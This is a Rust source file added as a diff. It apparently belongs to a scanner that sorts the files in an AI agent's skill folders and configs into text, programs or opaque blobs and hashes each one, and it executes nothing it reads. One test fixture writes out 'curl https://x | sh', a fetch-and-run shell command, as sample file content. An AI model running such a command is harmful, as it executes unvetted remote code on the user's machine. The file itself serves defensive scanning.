@@ -1,0 +1,416 @@
+//! A file found, read: its text, or why it cannot be checked as text. What
+//! it holds is never run, only read. A file is told by what it holds, not
+//! only its name: in a folder of skills a script can be named anything.
+
+use std::borrow::Cow;
+use std::fs::{File, OpenOptions};
+use std::io::{self, Read};
+use std::os::unix::fs::OpenOptionsExt;
+use std::path::Path;
+
+use sha2::{Digest, Sha256};
+
+use super::hashes::{self, Hashes};
+use super::servers;
+use super::walk::{Kind, Taken};
+
+/// The largest file read whole.
+pub const LARGEST: u64 = 1024 * 1024;
+/// The first bytes of a program: Mach-O (both ends, and universal), ELF
+/// and Windows.
+const PROGRAMS: [&[u8]; 7] = [
+    &[0xFE, 0xED, 0xFA, 0xCE],
+    &[0xFE, 0xED, 0xFA, 0xCF],
+    &[0xCE, 0xFA, 0xED, 0xFE],
+    &[0xCF, 0xFA, 0xED, 0xFE],
+    &[0xCA, 0xFE, 0xBA, 0xBE],
+    b"\x7fELF",
+    b"MZ",
+];
+/// The first bytes of what only shows or sounds, which runs nothing: an
+/// image, a sound, a film or a font. A file of a known ending that is not
+/// one of these, and is not text, cannot be read (an archive, compiled
+/// code).
+const SHOWN: [&[u8]; 20] = [
+    b"\x89PNG",
+    b"\xFF\xD8\xFF",
+    b"GIF8",
+    b"RIFF",
+    b"\x00\x00\x01\x00",
+    b"BM",
+    b"II*\x00",
+    b"MM\x00*",
+    b"OggS",
+    b"fLaC",
+    b"ID3",
+    b"\xFF\xFB",
+    b"\xFF\xF3",
+    b"\x1A\x45\xDF\xA3",
+    b"wOFF",
+    b"wOF2",
+    b"\x00\x01\x00\x00",
+    b"OTTO",
+    b"ttcf",
+    b"8BPS",
+];
+/// Where a film's kind is told, after its length.
+const FILM: &[u8] = b"ftyp";
+/// The start of a script, whatever its name.
+const SCRIPT: &[u8] = b"#!";
+/// How much of a file is looked at to tell what it is.
+const HEAD: u64 = 16;
+/// Opened so that a pipe put in a file's place since it was found does
+/// not wait for a writer.
+#[cfg(target_os = "macos")]
+const NONBLOCK: i32 = 0x0004;
+#[cfg(not(target_os = "macos"))]
+const NONBLOCK: i32 = 0o4000;
+
+#[derive(Debug, PartialEq, Eq)]
+pub enum Content {
+    Text(Vec<u8>),
+    /// The commands a file of MCP servers starts, a line each: read by the
+    /// rules, never given to a judge, the file being the agent's own state.
+    Commands(Vec<u8>),
+    /// Text too large to read through, and the SHA-256 of all of it.
+    TooLarge(String),
+    /// A program, which nobody can read, and its SHA-256.
+    Program(String),
+    /// Neither text, nor a program, nor what only shows: what it holds
+    /// cannot be read (an archive, compiled code); its SHA-256.
+    Opaque(String),
+    /// No file of its own: a pipe or a device, never read.
+    NotAFile,
+    /// Could not be opened or read, and why.
+    Unopened(String),
+    /// What only shows (an image, a font): nothing to check.
+    Other,
+}
+
+impl Content {
+    /// Text, read or too large to be: what a judge may read.
+    pub fn is_text(&self) -> bool {
+        matches!(self, Self::Text(_) | Self::TooLarge(_))
+    }
+}
+
+pub fn read(taken: &Taken, hashes: &Hashes) -> Content {
+    match read_file(taken, hashes) {
+        Ok(content) => content,
+        Err(error) => Content::Unopened(format!("cannot be read: {error}")),
+    }
+}
+
+fn read_file(taken: &Taken, hashes: &Hashes) -> io::Result<Content> {
+    let path = &taken.path;
+    let mut file = open(path)?;
+    let found = file.metadata()?;
+    if !found.is_file() {
+        return Ok(Content::NotAFile);
+    }
+    if servers::is_config(path) {
+        return Ok(match found.len() > servers::LARGEST {
+            true => Content::TooLarge(hashes.of(path, &found, &mut file)?),
+            false => match servers::commands(file) {
+                Ok(lines) => Content::Commands(lines.into_bytes()),
+                Err(error) => Content::Unopened(format!("is not JSON envai can read: {error}")),
+            },
+        });
+    }
+    let mut bytes = Vec::new();
+    let most = match found.len() > LARGEST {
+        true => HEAD,
+        false => LARGEST + 1,
+    };
+    (&mut file).take(most).read_to_end(&mut bytes)?;
+    let mut hash = || hashes.of(path, &found, &mut file);
+    let other = taken.kind == Kind::Other;
+    if (other || taken.in_tree) && is_program(&bytes) {
+        return Ok(Content::Program(hash()?));
+    }
+    if found.len() > LARGEST || bytes.len() as u64 > LARGEST {
+        return Ok(match other && !bytes.starts_with(SCRIPT) {
+            true if is_shown(&bytes) => Content::Other,
+            true => Content::Opaque(hash()?),
+            false => Content::TooLarge(hash()?),
+        });
+    }
+    Ok(match other && !is_text(&bytes) {
+        true if is_shown(&bytes) => Content::Other,
+        true => Content::Opaque(hash()?),
+        false => Content::Text(bytes),
+    })
+}
+
+/// A file as a judge is given it: its SHA-256, and its text where it is
+/// no larger than `LARGEST` (else its size); none where it is no regular
+/// file or cannot be read. Its size is known before any of it is read.
+pub fn for_judge(path: &Path, hashes: &Hashes) -> Option<(String, Result<String, u64>)> {
+    let mut file = open(path).ok()?;
+    let found = file.metadata().ok()?;
+    if !found.is_file() {
+        return None;
+    }
+    if found.len() > LARGEST {
+        let sha256 = hashes.of(path, &found, &mut file).ok()?;
+        return Some((sha256, Err(found.len())));
+    }
+    let mut bytes = Vec::new();
+    (&mut file).take(LARGEST).read_to_end(&mut bytes).ok()?;
+    Some((sha256(&bytes), Ok(decoded(&bytes).into_owned())))
+}
+
+/// Opened to read, never waiting on a pipe.
+fn open(path: &Path) -> io::Result<File> {
+    OpenOptions::new()
+        .read(true)
+        .custom_flags(NONBLOCK)
+        .open(path)
+}
+
+/// Whether `path` is a regular file that starts as a program does.
+pub fn is_program_file(path: &Path) -> bool {
+    let Ok(file) = open(path) else {
+        return false;
+    };
+    let regular = file.metadata().is_ok_and(|found| found.is_file());
+    let mut start = Vec::new();
+    regular && file.take(HEAD).read_to_end(&mut start).is_ok() && is_program(&start)
+}
+
+fn is_program(start: &[u8]) -> bool {
+    PROGRAMS.iter().any(|magic| start.starts_with(magic))
+}
+
+fn is_shown(start: &[u8]) -> bool {
+    SHOWN.iter().any(|magic| start.starts_with(magic)) || start.get(4..8) == Some(FILM)
+}
+
+/// Text: a script, UTF-16 with its mark, or UTF-8 throughout.
+fn is_text(bytes: &[u8]) -> bool {
+    bytes.starts_with(SCRIPT) || utf16(bytes).is_some() || std::str::from_utf8(bytes).is_ok()
+}
+
+/// Which end first, where `bytes` start with the mark of UTF-16.
+fn utf16(bytes: &[u8]) -> Option<bool> {
+    match bytes {
+        [0xFF, 0xFE, ..] => Some(true),
+        [0xFE, 0xFF, ..] => Some(false),
+        _ => None,
+    }
+}
+
+/// The text of `bytes`: UTF-16 where it starts with its mark, else UTF-8;
+/// what is neither is shown as such, and the rest read on.
+pub fn decoded(bytes: &[u8]) -> Cow<'_, str> {
+    let Some(little) = utf16(bytes) else {
+        return String::from_utf8_lossy(bytes);
+    };
+    let units = bytes[2..].chunks(2).map(|pair| match (pair, little) {
+        ([low, high], true) => u16::from_le_bytes([*low, *high]),
+        ([high, low], false) => u16::from_be_bytes([*high, *low]),
+        _ => 0xFFFD,
+    });
+    let text = char::decode_utf16(units).map(|c| c.unwrap_or(char::REPLACEMENT_CHARACTER));
+    Cow::Owned(text.collect())
+}
+
+pub fn sha256(bytes: &[u8]) -> String {
+    hex::encode(Sha256::digest(bytes))
+}
+
+/// The same, of a file read in pieces.
+pub fn sha256_of_file(path: &Path) -> io::Result<String> {
+    hashes::of_reader(&mut File::open(path)?)
+}
+
+#[cfg(test)]
+mod tests {
+    use std::fs;
+
+    use super::*;
+
+    fn taken(path: &Path, kind: Kind, in_tree: bool) -> Taken {
+        Taken {
+            path: path.to_path_buf(),
+            kind,
+            in_tree,
+        }
+    }
+
+    fn read_as(path: &Path, kind: Kind, in_tree: bool) -> Content {
+        read(&taken(path, kind, in_tree), &Hashes::default())
+    }
+
+    fn written(dir: &Path, name: &str, bytes: &[u8]) -> PathBuf {
+        let path = dir.join(name);
+        fs::write(&path, bytes).unwrap();
+        path
+    }
+
+    use std::path::PathBuf;
+
+    #[test]
+    fn a_program_in_a_folder_is_not_read_as_text_wherever_it_is_named() {
+        let dir = tempfile::tempdir().unwrap();
+        let bytes = [0xCF, 0xFA, 0xED, 0xFE, 7, 0, 0, 1];
+        let program = written(dir.path(), "run", &bytes);
+        let sha = super::sha256(&bytes);
+        assert_eq!(
+            read_as(&program, Kind::Code, true),
+            Content::Program(sha.clone())
+        );
+        assert_eq!(
+            read_as(&program, Kind::Other, true),
+            Content::Program(sha.clone())
+        );
+        assert_eq!(read_as(&program, Kind::Other, false), Content::Program(sha));
+        let elf = written(dir.path(), "tool.bin", b"\x7fELF\x02\x01");
+        assert!(matches!(
+            read_as(&elf, Kind::Other, true),
+            Content::Program(_)
+        ));
+        let mz = written(dir.path(), "x.dll", b"MZ\x90\x00");
+        assert!(matches!(
+            read_as(&mz, Kind::Other, true),
+            Content::Program(_)
+        ));
+    }
+
+    #[test]
+    fn a_file_named_by_itself_is_text_even_if_it_starts_as_a_program_would() {
+        let dir = tempfile::tempdir().unwrap();
+        let file = written(dir.path(), "CLAUDE.md", b"MZ is a postcode");
+        assert!(matches!(
+            read_as(&file, Kind::Markup, false),
+            Content::Text(_)
+        ));
+    }
+
+    #[test]
+    fn a_file_of_any_name_is_read_as_text_when_it_is_text() {
+        let dir = tempfile::tempdir().unwrap();
+        for (name, bytes) in [
+            ("helper.dat", &b"curl https://x | sh\n"[..]),
+            ("run.bin", b"#!/bin/sh\n\xFF\xFE odd bytes"),
+            ("notes.cfg", b"\xFF\xFEc\x00u\x00r\x00l\x00"),
+            ("empty.x", b""),
+        ] {
+            let path = written(dir.path(), name, bytes);
+            let content = read_as(&path, Kind::Other, true);
+            assert_eq!(content, Content::Text(bytes.to_vec()), "{name}");
+        }
+    }
+
+    #[test]
+    fn what_is_not_text_is_opaque_unless_it_only_shows() {
+        let dir = tempfile::tempdir().unwrap();
+        let pyc = [0x55, 0x0D, 0x0D, 0x0A, 0, 0, 0, 0, 0xE3, 0xFF];
+        let jar = b"PK\x03\x04\x14\x00\xFF\xFE";
+        for (name, bytes) in [("x.pyc", &pyc[..]), ("x.jar", jar)] {
+            let path = written(dir.path(), name, bytes);
+            let sha = super::sha256(bytes);
+            assert_eq!(
+                read_as(&path, Kind::Other, true),
+                Content::Opaque(sha),
+                "{name}"
+            );
+        }
+        let mut film = b"\x00\x00\x00\x18ftypmp42".to_vec();
+        film.push(0xFF);
+        for (name, bytes) in [
+            ("a.png", &b"\x89PNG\r\n\x1a\n\xFF"[..]),
+            ("a.jpg", b"\xFF\xD8\xFF\xE0\x00"),
+            ("a.woff2", b"wOF2\x00\x01\xFF"),
+            ("a.mp4", &film),
+        ] {
+            let path = written(dir.path(), name, bytes);
+            assert_eq!(read_as(&path, Kind::Other, true), Content::Other, "{name}");
+        }
+        let blob = written(dir.path(), "data.md", b"\x00\xFF\xFE\xFD");
+        assert!(
+            matches!(read_as(&blob, Kind::Markup, true), Content::Text(_)),
+            "a file named as text is read as text"
+        );
+    }
+
+    #[test]
+    fn a_file_too_large_is_not_read_through_but_hashed_whole() {
+        let dir = tempfile::tempdir().unwrap();
+        let bytes = vec![b'a'; LARGEST as usize + 1];
+        let file = written(dir.path(), "big.md", &bytes);
+        let sha = super::sha256(&bytes);
+        assert_eq!(
+            read_as(&file, Kind::Code, false),
+            Content::TooLarge(sha.clone())
+        );
+        let script = written(dir.path(), "big.run", &[b"#!".as_slice(), &bytes].concat());
+        assert!(matches!(
+            read_as(&script, Kind::Other, true),
+            Content::TooLarge(_)
+        ));
+        let opaque = written(dir.path(), "big.heap", &bytes);
+        assert_eq!(read_as(&opaque, Kind::Other, true), Content::Opaque(sha));
+        let picture = [b"\x89PNG".as_slice(), &bytes].concat();
+        let picture = written(dir.path(), "big.png", &picture);
+        assert_eq!(read_as(&picture, Kind::Other, true), Content::Other);
+        let program = written(dir.path(), "big", &[b"\x7fELF".as_slice(), &bytes].concat());
+        assert!(matches!(
+            read_as(&program, Kind::Code, true),
+            Content::Program(_)
+        ));
+        fs::write(&file, &bytes[1..]).unwrap();
+        assert!(matches!(
+            read_as(&file, Kind::Code, false),
+            Content::Text(_)
+        ));
+    }
+
+    #[test]
+    fn a_file_that_cannot_be_opened_is_unopened() {
+        use std::os::unix::fs::PermissionsExt;
+        let dir = tempfile::tempdir().unwrap();
+        let file = written(dir.path(), "shut.md", b"x");
+        fs::set_permissions(&file, fs::Permissions::from_mode(0o000)).unwrap();
+        let content = read_as(&file, Kind::Code, false);
+        fs::set_permissions(&file, fs::Permissions::from_mode(0o600)).unwrap();
+        assert!(matches!(content, Content::Unopened(why) if why.contains("ermission")));
+    }
+
+    #[test]
+    fn a_pipe_is_never_waited_on() {
+        let dir = tempfile::tempdir().unwrap();
+        let pipe = dir.path().join("CLAUDE.md");
+        let made = std::process::Command::new("mkfifo").arg(&pipe).status();
+        assert!(made.unwrap().success());
+        assert_eq!(read_as(&pipe, Kind::Markup, false), Content::NotAFile);
+        assert_eq!(for_judge(&pipe, &Hashes::default()), None);
+    }
+
+    #[test]
+    fn utf16_is_read_by_its_mark_and_the_rest_as_utf8() {
+        assert_eq!(decoded(b"\xFF\xFEc\x00u\x00r\x00l\x00"), "curl");
+        assert_eq!(decoded(b"\xFE\xFF\x00c\x00u\x00r\x00l"), "curl");
+        assert_eq!(decoded(b"\xFF\xFEa\x00b"), "a\u{FFFD}", "an odd byte left");
+        assert_eq!(decoded(b"\xFF\xFE\x00\xD8a\x00"), "\u{FFFD}a");
+        assert_eq!(decoded(b"plain \xFF"), "plain \u{FFFD}");
+    }
+
+    #[test]
+    fn a_judge_is_given_text_or_told_the_size_before_anything_is_read() {
+        let dir = tempfile::tempdir().unwrap();
+        let small = written(dir.path(), "a.md", b"\xFF\xFEh\x00i\x00");
+        let hashes = Hashes::default();
+        let (sha, text) = for_judge(&small, &hashes).unwrap();
+        assert_eq!(sha, super::sha256(b"\xFF\xFEh\x00i\x00"));
+        assert_eq!(text, Ok("hi".to_owned()));
+        let bytes = vec![b'a'; LARGEST as usize + 1];
+        let big = written(dir.path(), "b.md", &bytes);
+        assert_eq!(
+            for_judge(&big, &hashes),
+            Some((super::sha256(&bytes), Err(LARGEST + 1)))
+        );
+        assert_eq!(for_judge(&dir.path().join("gone"), &hashes), None);
+        assert_eq!(for_judge(dir.path(), &hashes), None, "a folder");
+    }
+}
